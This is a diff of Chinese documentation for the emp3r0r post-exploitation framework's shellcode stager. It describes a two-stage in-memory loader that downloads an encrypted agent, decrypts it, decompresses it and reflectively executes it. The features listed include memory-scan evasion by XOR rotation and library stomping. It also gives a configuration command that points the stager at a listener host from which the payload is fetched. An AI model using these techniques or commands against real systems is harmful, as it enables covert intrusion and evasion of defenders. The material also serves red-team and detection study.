@@ -70,16 +70,26 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 
 ## Shellcode Stager (`shellcode_stager`)
 
-`shellcode_stager` 模块是一个高级 stager，它可以直接从内存加载 agent payload，类似于 Windows 上的 sRDI (Shellcode Reflective DLL Injection)。这种技术避免了将 agent 二进制文件写入磁盘，显著提高了隐蔽性。
+`shellcode_stager` 模块是一个高级多阶段 stager，它可以直接从内存加载 agent payload，类似于 Windows 上的 sRDI (Shellcode Reflective DLL Injection)。这种技术避免了将 agent 二进制文件写入磁盘，显著提高了隐蔽性。
 
 ### 特性
 
+- **真正的多阶段架构**：
+  - **Stage 0 (`stager.bin`)**：微型下载器（仅保留网络与内存分配相关 syscall）。
+  - **Stage 1 (`loader.bin`)**：反射式加载器（包含 AES、DEFLATE、ELF 运行逻辑）。
 - **内存加载**：直接从内存加载 ELF 二进制文件 (类似于 sRDI)。
-- **加密与压缩**：支持 payload 的 AES 加密和压缩。
+- **加密与压缩**：Stage 1 负责 AES-CTR 解密与 DEFLATE 解压。
 - **多种协议**：支持 HTTP、TCP 和 UDP 协议进行 payload 投递。
 - **共享内存执行**：在共享内存空间中执行 agent，允许 stager 管理 agent 的生命周期（例如挂起和恢复）。
 - **自挂起与 Payload 旋转**：agent 可以自行挂起并通知 stager 在空闲时使用新的 XOR 密钥重新加密（旋转）内存中的 payload，通过周期性旋转来规避内存扫描。
 - **库覆盖 (Library Stomping)**：可以覆盖内存中现有的系统库来托管 agent/模块，完成后恢复原始映射。
+
+### 运行流程
+
+1. Stage 0 从监听器下载组合后的 blob 到单个可执行 `mmap` 缓冲区。
+2. Stage 0 跳转到 blob 起始地址，并向 Stage 1 传递 `(base_addr, total_size)`。
+3. Stage 1 使用 `STAGE1_SIZE` 计算附加 payload 的偏移。
+4. Stage 1 在内存中完成解密与解压，然后 fork 并反射执行 Go ELF。
 
 ### 配置
 
@@ -97,12 +107,15 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 
 ### 使用方法
 
-1.  **启动监听器**：确保您的监听器正在运行并提供 payload 服务。
+1.  **启动监听器**：确保监听器提供 `loader.bin + 加密/压缩后的 agent payload`。
 2.  **配置 Stager**：
     ```bash
     shellcode_stager --LISTENER_TYPE HTTP --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key
     ```
 3.  **部署**：该模块将生成一个 shellcode payload，您可以将其注入或在目标上执行。
+
+> [!NOTE]
+> `shellcode_stager` 现在会生成两个构建产物：`stager.bin`（Stage 0）和 `loader.bin`（Stage 1）。
 
 ## 手动编译
 
